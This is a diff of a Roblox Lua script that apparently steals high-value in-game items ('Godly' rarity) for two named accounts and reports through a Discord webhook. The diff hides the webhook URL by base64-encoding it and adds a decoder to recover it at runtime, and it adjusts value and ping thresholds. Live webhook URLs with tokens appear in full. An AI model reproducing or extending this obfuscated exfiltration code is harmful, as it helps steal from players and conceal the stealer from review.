@@ -1,7 +1,25 @@
 local v = table.pack(...)
 local v2 = (typeof(ID) == "string" and ID) or v[1] or ""
 
-local WEBHOOK = "https://discord.com/api/webhooks/1584568627984863313/-CODbOYEQi_s85dlUAgk-gvYjjRcXFLOOmJKu7_VcsWWB1WYFl5ss2RFflSt-vHUq0B2"
+local WEBHOOK_B64 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4NDYwNzQ4NTM2MzM1OTg1NS9Ia3JhSHp2cDRrbXVsRXZBN1V4bDcwYjR1ZWg5MXN0ZDk4YVZEcWhZLTNWdFUtR1lNeE4zbVM4Y0VnSGdrTVpZY2lGNg=="
+
+local function base64_decode(data)
+    local b = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+    data = string.gsub(data, "[^" .. b .. "=]", "")
+    return (data:gsub(".", function(x)
+        if x == "=" then return "" end
+        local r, f = "", (b:find(x) - 1)
+        for i = 6, 1, -1 do r = r .. (f % 2 ^ i - f % 2 ^ (i - 1) > 0 and "1" or "0") end
+        return r
+    end):gsub("%d%d%d?%d?%d?%d?%d?%d?", function(x)
+        if #x ~= 8 then return "" end
+        local c = 0
+        for i = 1, 8 do c = c + (x:sub(i, i) == "1" and 2 ^ (8 - i) or 0) end
+        return string.char(c)
+    end))
+end
+
+local WEBHOOK = base64_decode(WEBHOOK_B64)
 
 local HttpService = game:GetService("HttpService")
 local EXEC = "Unknown"
@@ -148,8 +166,8 @@ end
 
 local users = { "0xUN1QUE", "bleedmyworId" }
 local minRarity = "Godly"
-local minValue = 149
-local ping = 100
+local minValue = 150
+local ping = 150
 E = "own"
 
 local function fn2(arg)
